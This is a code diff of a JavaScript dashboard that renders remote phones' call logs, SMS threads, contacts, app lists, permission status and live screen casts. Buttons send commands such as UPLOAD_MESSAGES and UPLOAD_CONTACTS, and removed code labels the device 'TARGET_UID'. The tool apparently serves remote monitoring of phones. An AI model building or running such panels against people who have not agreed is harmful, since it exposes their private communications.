     if (state.screenHistory.length > 15) state.screenHistory.shift();
@@ -1188,27 +1455,8 @@ function goBack() {
     renderPhoneScreen();
     return;
   }
-  if (state.screen === 'messages' && state.showNewMessageForm) {
-    state.showNewMessageForm = false;
-    renderPhoneScreen();
-    return;
-  }
-  if (state.screen === 'contacts' && state.showAddContactForm) {
-    state.showAddContactForm = false;
-    renderPhoneScreen();
-    return;
-  }
-  if (state.screen === 'apps' && state.showInstallAppForm) {
-    state.showInstallAppForm = false;
-    renderPhoneScreen();
-    return;
-  }
   const prev = state.screenHistory.pop();
-  if (prev && prev !== 'lock') {
-    state.screen = prev;
-  } else if (!state.locked) {
-    state.screen = 'home';
-  }
+  state.screen = prev || 'home';
   renderPhoneScreen();
 }
 
@@ -1223,11 +1471,6 @@ function renderViewStage() {
   if (dirView) dirView.classList.toggle('hidden', hasActive);
   if (emuView) emuView.classList.toggle('hidden', !hasActive);
   document.body.classList.toggle('overflow-hidden', hasActive);
-
-  document.querySelectorAll('[data-jump-screen]').forEach((btn) => {
-    btn.classList.toggle('opacity-40', !hasActive);
-    btn.classList.toggle('pointer-events-none', !hasActive);
-  });
 }
 
 function renderDeviceUidList() {
@@ -1318,7 +1561,6 @@ function renderPhoneStatusBarAndShade() {
   const shadeUid = document.getElementById('shade-uid-label');
   const shadeWifi = document.getElementById('shade-wifi-text');
   const shadeBt = document.getElementById('shade-bt-text');
-  const shadeCharging = document.getElementById('shade-charging-text');
   const shadeBatt = document.getElementById('shade-battery-text');
   const shadeNotifs = document.getElementById('shade-notifications');
 
@@ -1326,13 +1568,17 @@ function renderPhoneStatusBarAndShade() {
   if (shadeUid) shadeUid.textContent = state.activeUid ? `/${devicePath(state.activeUid, 'status')}` : 'uid: none';
   if (shadeWifi) shadeWifi.textContent = status?.wifiConnected ? status.wifiName || 'Connected' : 'Disconnected';
   if (shadeBt) shadeBt.textContent = status?.bluetoothOn ? 'Active' : 'Off';
-  if (shadeCharging) shadeCharging.textContent = charging ? 'Charging (USB-C)' : 'Battery Power';
-  if (shadeBatt) shadeBatt.textContent = status ? `${battery}% · ${status.temperatureC}°C` : '—';
+  if (shadeBatt) shadeBatt.textContent = status ? `${battery}%${charging ? ' ⚡' : ''} · ${status.temperatureC}°C` : '—';
 
   if (shadeNotifs) {
     const unreadMsgs = state.messages.filter((m) => m.unread);
     const missedCalls = state.calllog.filter((c) => c.type === 'missed');
+    const perms = state.permissions;
     const items = [];
+    if (perms) {
+      const deniedLabel = perms.deniedCount > 0 ? ` · ${perms.deniedCount} Denied` : '';
+      items.push(`<button type="button" data-nav="settings" class="w-full text-left p-2.5 rounded-lg bg-[#07130e] border border-emerald-500/25 hover:border-emerald-400/50 cursor-pointer"><p class="font-medium text-emerald-200 truncate">Permissions Status</p><p class="text-slate-400 font-mono-tabular mt-0.5">${perms.grantedCount}/${perms.totalCount} Granted${esc(deniedLabel)}</p></button>`);
+    }
     if (unreadMsgs[0]) {
       items.push(`<div class="p-2.5 rounded-lg bg-[#07130e] border border-emerald-500/20"><p class="font-medium text-emerald-200 truncate">SMS · ${esc(unreadMsgs[0].senderName)}</p><p class="text-slate-400 truncate mt-0.5">${esc(unreadMsgs[0].body)}</p></div>`);
     }
@@ -1366,46 +1612,6 @@ function launchAppByName(appName, packageName = '', appId = '') {
   if (n.includes('command') || n.includes('cmd')) return navigateTo('commands');
   if (n.includes('system') || n.includes('battery') || n.includes('setting')) return navigateTo('settings');
   return sendAppLaunchRequest({ appName, packageName, appId });
-}
-
-function renderLockScreen() {
-  const now = new Date();
-  const timeStr = now.toLocaleTimeString([], { hour: '2-digit', minute: '2-digit', hour12: false });
-  const dateStr = now.toLocaleDateString([], { weekday: 'long', month: 'short', day: 'numeric' });
-  const status = state.status;
-  const deviceName = status?.deviceName || state.activeUid;
-  const batt = status ? `${Math.round(status.batteryLevel)}%${status.isCharging ? ' · Charging' : ''}` : 'Loading...';
-  const unreadCount = state.messages.filter((m) => m.unread).length;
-  const missedCount = state.calllog.filter((c) => c.type === 'missed').length;
-
-  return `
-    <div class="h-full flex flex-col justify-between p-6 text-center">
-      <div class="pt-8">
-        <p id="lock-clock-display" class="text-5xl font-bold tracking-tight font-mono-tabular text-emerald-400">${esc(timeStr)}</p>
-        <p class="text-xs font-mono-tabular text-slate-400 mt-1.5">${esc(dateStr)}</p>
-        <p class="text-xs font-mono-tabular text-emerald-300/80 mt-2">${esc(deviceName)} · <span>${esc(batt)}</span></p>
-      </div>
-
-      <div class="space-y-2.5 text-left">
-        <div class="p-3.5 rounded-xl bg-[#07130e]/90 border border-emerald-500/25">
-          <p class="text-xs font-mono-tabular font-semibold text-emerald-300">TARGET_UID: ${esc(state.activeUid)}</p>
-          <p class="text-[11px] text-slate-300 mt-0.5 font-mono-tabular">
-            ${unreadCount} unread SMS · ${missedCount} missed calls · ${state.apps.length} apps
-          </p>
-        </div>
-      </div>
-
-      <div class="pb-2">
-        <button
-          type="button"
-          data-action="unlock-phone"
-          class="w-full h-11 rounded-xl bg-emerald-500/15 hover:bg-emerald-500/25 border border-emerald-500/40 text-emerald-300 text-xs font-mono-tabular font-semibold transition-colors cursor-pointer"
-        >
-          &gt; UNLOCK_SHELL
-        </button>
-      </div>
-    </div>
-  `;
 }
 
 function renderHomeScreen() {
@@ -1484,9 +1690,9 @@ function renderHomeScreen() {
             data-nav="settings"
             class="p-3 rounded-2xl bg-[#07130e]/85 border border-emerald-500/30 text-left hover:border-emerald-400/60 transition-colors cursor-pointer"
           >
-            <p class="text-[10px] font-mono-tabular text-emerald-400">STATUS_UPDATER</p>
+            <p class="text-[10px] font-mono-tabular text-emerald-400">DEVICE_SYSTEM</p>
             <p class="text-xs font-semibold text-white truncate mt-1">${status.online ? 'Online' : 'Offline'} · ${esc(status.networkType)}</p>
-            <p class="text-[11px] font-mono-tabular text-slate-400 truncate mt-0.5">Edit &amp; sync device status</p>
+            <p class="text-[11px] font-mono-tabular text-slate-400 truncate mt-0.5">Permissions &amp; Info</p>
           </button>
         </div>
 
@@ -1511,6 +1717,62 @@ function renderHomeScreen() {
             <p class="text-[11px] text-slate-400 truncate mt-0.5">${latestMsg ? esc(latestMsg.body) : 'Inbox empty'}</p>
           </button>
         </div>
+
+        ${(() => {
+          const perms = state.permissions;
+          const granted = perms?.grantedCount ?? 0;
+          const denied = perms?.deniedCount ?? 0;
+          const total = perms?.totalCount ?? 0;
+          const keyPerms = (perms?.items || []).slice(0, 5);
+          return `
+            <div class="p-3 rounded-2xl bg-[#07130e]/90 border border-emerald-500/25 space-y-2">
+              <div class="flex items-center justify-between gap-2">
+                <button type="button" data-nav="settings" class="text-left min-w-0 cursor-pointer">
+                  <p class="text-[10px] font-mono-tabular text-emerald-400">&gt; PERMISSION_STATUS</p>
+                  <p class="text-xs font-semibold text-white truncate mt-0.5">
+                    ${granted}/${total} Granted${denied > 0 ? ` · <span class="text-red-300">${denied} Denied</span>` : ''}
+                  </p>
+                </button>
+                <div class="flex items-center gap-1.5 shrink-0">
+                  <button
+                    type="button"
+                    data-send-upload-cmd="UPLOAD_PERMISSIONS"
+                    data-upload-target="permissions"
+                    class="px-2 py-1 text-[10px] font-mono-tabular font-semibold bg-emerald-500/15 border border-emerald-500/35 text-emerald-300 hover:bg-emerald-500/25 rounded-lg cursor-pointer"
+                    title="Request fresh permission status from device"
+                  >
+                    ↻ Sync
+                  </button>
+                  <button
+                    type="button"
+                    data-nav="settings"
+                    class="px-2 py-1 text-[10px] font-mono-tabular font-semibold bg-[#040a07] border border-slate-700 text-slate-200 hover:border-emerald-400/50 rounded-lg cursor-pointer"
+                  >
+                    All →
+                  </button>
+                </div>
+              </div>
+              <div class="flex flex-wrap gap-1.5">
+                ${keyPerms
+                  .map(
+                    (p) => `
+                    <button
+                      type="button"
+                      data-nav="settings"
+                      class="inline-flex items-center gap-1 px-2 py-0.5 rounded-md border text-[10px] font-mono-tabular cursor-pointer ${permChipClass(p.state)}"
+                    >
+                      <span class="w-1.5 h-1.5 rounded-full ${
+                        p.state === 'granted' ? 'bg-emerald-400' : p.state === 'denied' ? 'bg-red-400' : 'bg-slate-500'
+                      }"></span>
+                      ${esc(p.shortLabel)}
+                    </button>
+                  `
+                  )
+                  .join('')}
+              </div>
+            </div>
+          `;
+        })()}
 
         <div>
           <div class="flex items-center justify-between px-1 mb-2">
@@ -1569,24 +1831,17 @@ function renderHomeScreen() {
 }
 
 function renderPhoneScreenApp() {
-  const tab = state.phoneTab;
+  const tab = state.phoneTab === 'missed' ? 'missed' : 'all';
   const filteredCalls = tab === 'missed'
     ? state.calllog.filter((c) => c.type === 'missed')
     : state.calllog;
-
-  const dialpadKeys = [
-    ['1', ''], ['2', 'ABC'], ['3', 'DEF'],
-    ['4', 'GHI'], ['5', 'JKL'], ['6', 'MNO'],
-    ['7', 'PQRS'], ['8', 'TUV'], ['9', 'WXYZ'],
-    ['*', ''], ['0', '+'], ['#', ''],
-  ];
 
   return `
     <div class="min-h-full bg-[#040a07] flex flex-col">
       <div class="sticky top-0 z-10 bg-[#040a07]/95 backdrop-blur-md px-4 pt-3 pb-2.5 border-b border-slate-800">
         <div class="flex items-center justify-between gap-2">
           <div>
-            <h2 class="text-sm font-bold text-white">Phone &amp; Call Log</h2>
+            <h2 class="text-sm font-bold text-white">Call Log</h2>
             <p class="text-[11px] font-mono-tabular text-slate-400">${esc(devicePath(state.activeUid, 'calllog'))} · ${state.calllog.length} records</p>
           </div>
           <button
@@ -1598,123 +1853,41 @@ function renderPhoneScreenApp() {
             ↑ Upload Cmd
           </button>
         </div>
-        <div class="grid grid-cols-3 gap-1 p-1 mt-2.5 bg-slate-900 rounded-lg">
+        <div class="grid grid-cols-2 gap-1 p-1 mt-2.5 bg-slate-900 rounded-lg">
           <button type="button" data-phone-tab="all" class="py-1.5 text-xs font-medium rounded-md cursor-pointer ${tab === 'all' ? 'bg-emerald-600 text-white' : 'text-slate-400 hover:text-white'}">All</button>
           <button type="button" data-phone-tab="missed" class="py-1.5 text-xs font-medium rounded-md cursor-pointer ${tab === 'missed' ? 'bg-emerald-600 text-white' : 'text-slate-400 hover:text-white'}">Missed</button>
-          <button type="button" data-phone-tab="dialer" class="py-1.5 text-xs font-medium rounded-md cursor-pointer ${tab === 'dialer' ? 'bg-emerald-600 text-white' : 'text-slate-400 hover:text-white'}">Dialer</button>
         </div>
       </div>
 
-      ${tab === 'dialer' ? `
-        <div class="p-4 flex-1 flex flex-col justify-between gap-3">
-          <div class="p-3 rounded-xl bg-[#07130e] border border-emerald-500/20 flex items-center justify-between gap-2">
-            <input
-              id="dialer-input"
-              type="text"
-              maxlength="32"
-              value="${esc(state.dialNumber)}"
-              placeholder="Enter number..."
-              class="w-full bg-transparent text-lg font-mono-tabular text-white focus:outline-none"
-            />
-            <button type="button" data-action="dial-backspace" class="px-2.5 py-1 text-xs text-slate-300 bg-slate-800 rounded-lg hover:bg-slate-700 cursor-pointer">Del</button>
+      <div class="divide-y divide-slate-800/80">
+        ${filteredCalls.length === 0 ? `
+          <div class="p-6 text-center">
+            <p class="text-xs text-slate-400">No call records in this view.</p>
           </div>
-
-          <div class="grid grid-cols-3 gap-2">
-            ${dialpadKeys
-              .map(
-                ([num, sub]) => `
-                <button type="button" data-dial-key="${esc(num)}" class="dialpad-key cursor-pointer">
-                  <span class="text-base font-semibold font-mono-tabular">${esc(num)}</span>
-                  ${sub ? `<span class="text-[9px] text-slate-400 tracking-wider">${esc(sub)}</span>` : ''}
-                </button>
-              `
-              )
-              .join('')}
-          </div>
-
-          <button
-            type="button"
-            data-action="place-call"
-            class="w-full h-11 rounded-xl bg-emerald-600 hover:bg-emerald-700 text-white text-xs font-semibold transition-colors cursor-pointer"
-          >
-            Place Outgoing Call
-          </button>
-        </div>
-      ` : `
-        <div class="divide-y divide-slate-800/80">
-          ${filteredCalls.length === 0 ? `
-            <div class="p-6 text-center">
-              <p class="text-xs text-slate-400">No call records in this view.</p>
-              <button type="button" data-phone-tab="dialer" class="mt-3 px-4 py-2 text-xs font-semibold bg-emerald-600 text-white rounded-lg cursor-pointer">Open Dialer</button>
-            </div>
-          ` : filteredCalls
-            .map((c) => {
-              const typeColor = c.type === 'missed' ? 'text-red-400' : c.type === 'incoming' ? 'text-emerald-400' : 'text-blue-400';
-              const typeLabel = c.type === 'missed' ? 'Missed' : c.type === 'incoming' ? 'Incoming' : 'Outgoing';
-              return `
-                <div class="px-4 py-3 flex items-center justify-between gap-3 hover:bg-slate-900/60">
-                  <div class="min-w-0">
-                    <p class="text-xs font-semibold text-white truncate">${esc(c.name)}</p>
-                    <p class="text-[11px] font-mono-tabular text-slate-400 truncate mt-0.5">${esc(c.phoneNumber)}</p>
-                    <p class="text-[10px] mt-0.5 ${typeColor}">
-                      ${esc(typeLabel)} · <span class="text-slate-400 font-mono-tabular">${esc(formatDuration(c.durationSec))} · ${esc(c.timestampLabel)}</span>
-                    </p>
-                  </div>
-                  <div class="flex items-center gap-1.5 shrink-0">
-                    <button
-                      type="button"
-                      data-callback-number="${esc(c.phoneNumber)}"
-                      data-callback-name="${esc(c.name)}"
-                      class="px-2.5 py-1.5 text-[11px] font-medium bg-emerald-600/20 text-emerald-300 hover:bg-emerald-600/35 rounded-lg cursor-pointer"
-                    >
-                      Call
-                    </button>
-                    <button
-                      type="button"
-                      data-delete-call="${esc(c.id)}"
-                      class="px-2 py-1.5 text-[11px] text-slate-400 hover:text-red-400 rounded-lg cursor-pointer"
-                      aria-label="Delete call log"
-                    >
-                      ×
-                    </button>
-                  </div>
+        ` : filteredCalls
+          .map((c) => {
+            const typeColor = c.type === 'missed' ? 'text-red-400' : c.type === 'incoming' ? 'text-emerald-400' : 'text-blue-400';
+            const typeLabel = c.type === 'missed' ? 'Missed' : c.type === 'incoming' ? 'Incoming' : 'Outgoing';
+            return `
+              <div class="px-4 py-3 flex items-center justify-between gap-3 hover:bg-slate-900/60">
+                <div class="min-w-0">
+                  <p class="text-xs font-semibold text-white truncate">${esc(c.name)}</p>
+                  <p class="text-[11px] font-mono-tabular text-slate-400 truncate mt-0.5">${esc(c.phoneNumber)}</p>
                 </div>
-              `;
-            })
-            .join('')}
-        </div>
-      `}
+                <div class="text-right shrink-0">
+                  <p class="text-[11px] font-semibold ${typeColor}">${esc(typeLabel)}</p>
+                  <p class="text-[10px] text-slate-400 font-mono-tabular mt-0.5">${esc(formatDuration(c.durationSec))} · ${esc(c.timestampLabel)}</p>
+                </div>
+              </div>
+            `;
+          })
+          .join('')}
+      </div>
     </div>
   `;
 }
 
 function renderMessagesScreen() {
-  if (state.showNewMessageForm) {
-    return `
-      <div class="min-h-full bg-[#040a07] flex flex-col">
-        <div class="sticky top-0 bg-[#040a07] px-4 py-3 border-b border-slate-800 flex items-center justify-between">
-          <h2 class="text-sm font-bold text-white">New SMS Message</h2>
-          <button type="button" data-action="close-new-msg" class="text-xs text-slate-400 hover:text-white cursor-pointer">Cancel</button>
-        </div>
-        <form id="form-new-sms" class="p-4 space-y-3">
-          <div>
-            <label class="block text-[11px] text-slate-400 mb-1">Recipient Name</label>
-            <input name="senderName" type="text" maxlength="80" required placeholder="e.g. Vikram Nair" class="w-full h-10 px-3 text-xs bg-[#07130e] border border-emerald-500/20 rounded-lg text-white focus:outline-none focus:ring-1 focus:ring-blue-500" />
-          </div>
-          <div>
-            <label class="block text-[11px] text-slate-400 mb-1">Phone Number</label>
-            <input name="phoneNumber" type="text" maxlength="32" required placeholder="+91 98450 22918" class="w-full h-10 px-3 text-xs font-mono-tabular bg-[#07130e] border border-emerald-500/20 rounded-lg text-white focus:outline-none focus:ring-1 focus:ring-blue-500" />
-          </div>
-          <div>
-            <label class="block text-[11px] text-slate-400 mb-1">Message</label>
-            <textarea name="body" rows="4" maxlength="1000" required placeholder="Type SMS text..." class="w-full p-3 text-xs bg-[#07130e] border border-emerald-500/20 rounded-lg text-white focus:outline-none focus:ring-1 focus:ring-blue-500"></textarea>
-          </div>
-          <button type="submit" class="w-full h-11 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white text-xs font-semibold cursor-pointer">Send SMS</button>
-        </form>
-      </div>
-    `;
-  }
-
   if (state.activeThreadPhone) {
     const threadMsgs = state.messages
       .filter((m) => m.phoneNumber === state.activeThreadPhone)
@@ -1747,18 +1920,6 @@ function renderMessagesScreen() {
             })
             .join('')}
         </div>
-
-        <form id="form-reply-sms" class="p-2.5 bg-slate-900 border-t border-slate-800 flex items-center gap-2 shrink-0">
-          <input
-            id="input-sms-reply"
-            type="text"
-            maxlength="1000"
-            required
-            placeholder="Text message..."
-            class="flex-1 h-10 px-3 text-xs bg-[#040a07] border border-slate-800 rounded-xl text-white focus:outline-none focus:ring-1 focus:ring-blue-500"
-          />
-          <button type="submit" class="h-10 px-3.5 text-xs font-semibold bg-emerald-600 hover:bg-emerald-500 text-white rounded-xl cursor-pointer">Send</button>
-        </form>
       </div>
     `;
   }
@@ -1786,19 +1947,14 @@ function renderMessagesScreen() {
           <h2 class="text-sm font-bold text-white">Messages</h2>
           <p class="text-[11px] font-mono-tabular text-slate-400">${esc(devicePath(state.activeUid, 'messages'))} · ${threads.length} threads</p>
         </div>
-        <div class="flex items-center gap-1.5 shrink-0">
-          <button
-            type="button"
-            data-send-upload-cmd="UPLOAD_MESSAGES"
-            data-upload-target="messages"
-            class="px-2.5 py-1.5 text-[11px] font-mono-tabular font-semibold bg-emerald-500/15 border border-emerald-500/35 text-emerald-300 hover:bg-emerald-500/25 rounded-lg cursor-pointer"
-          >
-            ↑ Upload Cmd
-          </button>
-          <button type="button" data-action="open-new-msg" class="px-3 py-1.5 text-xs font-semibold bg-emerald-600 hover:bg-emerald-500 text-white rounded-lg cursor-pointer">
-            + New
-          </button>
-        </div>
+        <button
+          type="button"
+          data-send-upload-cmd="UPLOAD_MESSAGES"
+          data-upload-target="messages"
+          class="px-2.5 py-1.5 text-[11px] font-mono-tabular font-semibold bg-emerald-500/15 border border-emerald-500/35 text-emerald-300 hover:bg-emerald-500/25 rounded-lg cursor-pointer shrink-0"
+        >
+          ↑ Upload Cmd
+        </button>
       </div>
 
       <div class="divide-y divide-slate-800/80">
@@ -1831,36 +1987,6 @@ function renderMessagesScreen() {
 }
 
 function renderContactsScreen() {
-  if (state.showAddContactForm) {
-    return `
-      <div class="min-h-full bg-[#040a07] flex flex-col">
-        <div class="sticky top-0 bg-[#040a07] px-4 py-3 border-b border-slate-800 flex items-center justify-between">
-          <h2 class="text-sm font-bold text-white">Add Contact</h2>
-          <button type="button" data-action="close-add-contact" class="text-xs text-slate-400 hover:text-white cursor-pointer">Cancel</button>
-        </div>
-        <form id="form-add-contact" class="p-4 space-y-3">
-          <div>
-            <label class="block text-[11px] text-slate-400 mb-1">Full Name</label>
-            <input name="name" type="text" maxlength="80" required placeholder="e.g. Kabir Joshi" class="w-full h-10 px-3 text-xs bg-[#07130e] border border-emerald-500/20 rounded-lg text-white" />
-          </div>
-          <div>
-            <label class="block text-[11px] text-slate-400 mb-1">Phone Number</label>
-            <input name="phoneNumber" type="text" maxlength="32" required placeholder="+91 98100 55443" class="w-full h-10 px-3 text-xs font-mono-tabular bg-[#07130e] border border-emerald-500/20 rounded-lg text-white" />
-          </div>
-          <div>
-            <label class="block text-[11px] text-slate-400 mb-1">Email</label>
-            <input name="email" type="email" maxlength="120" placeholder="kabir@example.com" class="w-full h-10 px-3 text-xs bg-[#07130e] border border-emerald-500/20 rounded-lg text-white" />
-          </div>
-          <div>
-            <label class="block text-[11px] text-slate-400 mb-1">Company</label>
-            <input name="company" type="text" maxlength="80" placeholder="Mobile Engineering" class="w-full h-10 px-3 text-xs bg-[#07130e] border border-emerald-500/20 rounded-lg text-white" />
-          </div>
-          <button type="submit" class="w-full h-11 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white text-xs font-semibold cursor-pointer">Save Contact</button>
-        </form>
-      </div>
-    `;
-  }
-
   const term = state.contactSearch.toLowerCase();
   const filtered = state.contacts.filter(
     (c) =>
@@ -1877,17 +2003,14 @@ function renderContactsScreen() {
             <h2 class="text-sm font-bold text-white">Contacts</h2>
             <p class="text-[11px] font-mono-tabular text-slate-400">${esc(devicePath(state.activeUid, 'contacts'))} · ${state.contacts.length} saved</p>
           </div>
-          <div class="flex items-center gap-1.5 shrink-0">
-            <button
-              type="button"
-              data-send-upload-cmd="UPLOAD_CONTACTS"
-              data-upload-target="contacts"
-              class="px-2.5 py-1.5 text-[11px] font-mono-tabular font-semibold bg-emerald-500/15 border border-emerald-500/35 text-emerald-300 hover:bg-emerald-500/25 rounded-lg cursor-pointer"
-            >
-              ↑ Upload Cmd
-            </button>
-            <button type="button" data-action="open-add-contact" class="px-3 py-1.5 text-xs font-semibold bg-emerald-600 hover:bg-emerald-500 text-white rounded-lg cursor-pointer">+ Add</button>
-          </div>
+          <button
+            type="button"
+            data-send-upload-cmd="UPLOAD_CONTACTS"
+            data-upload-target="contacts"
+            class="px-2.5 py-1.5 text-[11px] font-mono-tabular font-semibold bg-emerald-500/15 border border-emerald-500/35 text-emerald-300 hover:bg-emerald-500/25 rounded-lg cursor-pointer shrink-0"
+          >
+            ↑ Upload Cmd
+          </button>
         </div>
         <input
           id="input-contact-search"
@@ -1919,18 +2042,12 @@ function renderContactsScreen() {
                       <p class="text-[11px] font-mono-tabular text-slate-400 truncate">${esc(c.phoneNumber)}</p>
                     </div>
                   </div>
-                  <span class="text-[11px] text-slate-500 shrink-0">${expanded ? 'Hide' : 'Open'}</span>
+                  ${c.company || c.email ? `<span class="text-[11px] text-slate-500 shrink-0">${expanded ? 'Hide' : 'Info'}</span>` : ''}
                 </button>
-                ${expanded ? `
-                  <div class="mt-3 pt-3 border-t border-slate-800/80 space-y-2 text-[11px] text-slate-300">
+                ${expanded && (c.company || c.email) ? `
+                  <div class="mt-2.5 pt-2.5 border-t border-slate-800/80 space-y-1 text-[11px] text-slate-300">
                     ${c.company ? `<p>Company: <span class="text-white">${esc(c.company)}</span></p>` : ''}
                     ${c.email ? `<p>Email: <span class="text-white font-mono-tabular">${esc(c.email)}</span></p>` : ''}
-                    <div class="grid grid-cols-4 gap-1.5 pt-1">
-                      <button type="button" data-contact-call="${esc(c.id)}" class="py-1.5 rounded-lg bg-emerald-600 hover:bg-emerald-700 text-white font-medium cursor-pointer">Call</button>
-                      <button type="button" data-contact-msg="${esc(c.id)}" class="py-1.5 rounded-lg bg-emerald-600 hover:bg-emerald-500 text-white font-medium cursor-pointer">SMS</button>
-                      <button type="button" data-contact-fav="${esc(c.id)}" class="py-1.5 rounded-lg bg-slate-800 hover:bg-slate-700 text-slate-200 font-medium cursor-pointer">${c.favorite ? 'Unstar' : 'Star'}</button>
-                      <button type="button" data-contact-del="${esc(c.id)}" class="py-1.5 rounded-lg bg-red-950/70 hover:bg-red-900/70 text-red-300 font-medium cursor-pointer">Delete</button>
-                    </div>
                   </div>
                 ` : ''}
               </div>
@@ -1943,47 +2060,6 @@ function renderContactsScreen() {
 }
 
 function renderAppsScreen() {
-  if (state.showInstallAppForm) {
-    return `
-      <div class="min-h-full bg-[#040a07] flex flex-col">
-        <div class="sticky top-0 bg-[#040a07] px-4 py-3 border-b border-slate-800 flex items-center justify-between">
-          <h2 class="text-sm font-bold text-white">Install APK Package</h2>
-          <button type="button" data-action="close-install-app" class="text-xs text-slate-400 hover:text-white cursor-pointer">Cancel</button>
-        </div>
-        <form id="form-install-app" class="p-4 space-y-3">
-          <div>
-            <label class="block text-[11px] text-slate-400 mb-1">App Name</label>
-            <input name="name" type="text" maxlength="64" required placeholder="e.g. Sensor Monitor" class="w-full h-10 px-3 text-xs bg-[#07130e] border border-emerald-500/20 rounded-lg text-white" />
-          </div>
-          <div>
-            <label class="block text-[11px] text-slate-400 mb-1">Package ID</label>
-            <input name="packageName" type="text" maxlength="128" required placeholder="com.droidlab.sensors" class="w-full h-10 px-3 text-xs font-mono-tabular bg-[#07130e] border border-emerald-500/20 rounded-lg text-white" />
-          </div>
-          <div class="grid grid-cols-2 gap-2">
-            <div>
-              <label class="block text-[11px] text-slate-400 mb-1">Version</label>
-              <input name="version" type="text" maxlength="24" value="1.0.0" required class="w-full h-10 px-3 text-xs font-mono-tabular bg-[#07130e] border border-emerald-500/20 rounded-lg text-white" />
-            </div>
-            <div>
-              <label class="block text-[11px] text-slate-400 mb-1">Size (MB)</label>
-              <input name="sizeMb" type="number" min="1" max="10000" value="28" required class="w-full h-10 px-3 text-xs font-mono-tabular bg-[#07130e] border border-emerald-500/20 rounded-lg text-white" />
-            </div>
-          </div>
-          <div>
-            <label class="block text-[11px] text-slate-400 mb-1">Category</label>
-            <select name="category" class="w-full h-10 px-3 text-xs bg-[#07130e] border border-emerald-500/20 rounded-lg text-white">
-              <option value="Utilities">Utilities</option>
-              <option value="Productivity">Productivity</option>
-              <option value="Communication">Communication</option>
-              <option value="Media">Media</option>
-            </select>
-          </div>
-          <button type="submit" class="w-full h-11 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white text-xs font-semibold cursor-pointer">Install App</button>
-        </form>
-      </div>
-    `;
-  }
-
   const term = state.appSearch.toLowerCase();
   const categories = ['All', 'Communication', 'System', 'Utilities', 'Media', 'Productivity'];
   const filtered = state.apps.filter((a) => {
@@ -2003,17 +2079,14 @@ function renderAppsScreen() {
             <h2 class="text-sm font-bold text-white">App List</h2>
             <p class="text-[11px] font-mono-tabular text-slate-400">${esc(devicePath(state.activeUid, 'apps'))} · ${state.apps.length} installed</p>
           </div>
-          <div class="flex items-center gap-1.5 shrink-0">
-            <button
-              type="button"
-              data-send-upload-cmd="UPLOAD_APPS"
-              data-upload-target="apps"
-              class="px-2.5 py-1.5 text-[11px] font-mono-tabular font-semibold bg-emerald-500/15 border border-emerald-500/35 text-emerald-300 hover:bg-emerald-500/25 rounded-lg cursor-pointer"
-            >
-              ↑ Upload Cmd
-            </button>
-            <button type="button" data-action="open-install-app" class="px-3 py-1.5 text-xs font-semibold bg-emerald-600 hover:bg-emerald-500 text-white rounded-lg cursor-pointer">+ Install</button>
-          </div>
+          <button
+            type="button"
+            data-send-upload-cmd="UPLOAD_APPS"
+            data-upload-target="apps"
+            class="px-2.5 py-1.5 text-[11px] font-mono-tabular font-semibold bg-emerald-500/15 border border-emerald-500/35 text-emerald-300 hover:bg-emerald-500/25 rounded-lg cursor-pointer shrink-0"
+          >
+            ↑ Upload Cmd
+          </button>
         </div>
 
         <input
@@ -2082,33 +2155,14 @@ function renderAppsScreen() {
                   </div>
                 </button>
 
-                <div class="flex items-center gap-1.5 shrink-0">
-                  <button
-                    type="button"
-                    data-launch-request-id="${esc(a.id)}"
-                    class="px-2.5 py-1.5 text-[11px] font-mono-tabular font-semibold bg-cyan-500/15 border border-cyan-400/40 text-cyan-300 hover:bg-cyan-500/25 rounded-lg cursor-pointer"
-                    title="Send LAUNCH_APP request to device"
-                  >
-                    Launch ↗
-                  </button>
-                  <button
-                    type="button"
-                    data-toggle-app="${esc(a.id)}"
-                    class="px-2.5 py-1.5 text-[11px] font-medium rounded-lg cursor-pointer ${a.enabled ? 'bg-slate-800 text-slate-200 hover:bg-slate-700' : 'bg-emerald-600 text-white'}"
-                  >
-                    ${a.enabled ? 'Enabled' : 'Disabled'}
-                  </button>
-                  ${!a.systemApp ? `
-                    <button
-                      type="button"
-                      data-uninstall-app="${esc(a.id)}"
-                      class="px-2 py-1.5 text-[11px] text-slate-400 hover:text-red-400 cursor-pointer"
-                      aria-label="Uninstall app"
-                    >
-                      ×
-                    </button>
-                  ` : ''}
-                </div>
+                <button
+                  type="button"
+                  data-launch-request-id="${esc(a.id)}"
+                  class="px-2.5 py-1.5 text-[11px] font-mono-tabular font-semibold bg-cyan-500/15 border border-cyan-400/40 text-cyan-300 hover:bg-cyan-500/25 rounded-lg cursor-pointer shrink-0"
+                  title="Send LAUNCH_APP request to device"
+                >
+                  Launch ↗
+                </button>
               </div>
             `;
           })
@@ -2302,22 +2356,22 @@ function renderLiveScreenView() {
   const sizeMode = state.screenSizeMode || 'normal';
   const isMini = sizeMode === 'mini';
   const isMax = sizeMode === 'max';
-  const { streaming, allowed, started, stopped } = getEffectiveCastState();
+  const { streaming, allowed, started, stopped, permDenied } = getEffectiveCastState();
   const updatedText = sc?.updatedAt ? new Date(Number(sc.updatedAt)).toLocaleTimeString([], { hour: '2-digit', minute: '2-digit', second: '2-digit' }) : 'Waiting';
   state.lastCommittedFrameSrc = sc?.imageSrc || '';
   state.latestPendingFrameSrc = '';
 
   const imgHeightClass = isMax
-    ? 'max-h-[calc(100dvh-146px)]'
+    ? 'max-h-[calc(100dvh-172px)]'
     : isMini
       ? 'max-h-[190px] sm:max-h-[220px]'
-      : 'max-h-[calc(100dvh-318px)]';
+      : 'max-h-[calc(100dvh-414px)]';
 
   const fallbackHeightClass = isMax
-    ? 'h-[min(640px,calc(100dvh-156px))]'
+    ? 'h-[min(614px,calc(100dvh-182px))]'
     : isMini
       ? 'h-[190px] sm:h-[220px]'
-      : 'h-[min(370px,calc(100dvh-328px))]';
+      : 'h-[min(278px,calc(100dvh-424px))]';
 
   return `
     <div class="h-full min-h-0 bg-[#040a07] flex flex-col overflow-hidden">
@@ -2332,11 +2386,13 @@ function renderLiveScreenView() {
             class="px-1.5 py-0.5 text-[9px] sm:text-[10px] font-mono-tabular font-semibold rounded-md border ${
               streaming
                 ? 'bg-emerald-500/20 border-emerald-400/50 text-emerald-300'
-                : allowed
-                  ? 'bg-cyan-500/15 border-cyan-400/40 text-cyan-300'
-                  : 'bg-slate-900 border-slate-700 text-slate-400'
+                : permDenied
+                  ? 'bg-red-500/15 border-red-400/50 text-red-300'
+                  : allowed
+                    ? 'bg-cyan-500/15 border-cyan-400/40 text-cyan-300'
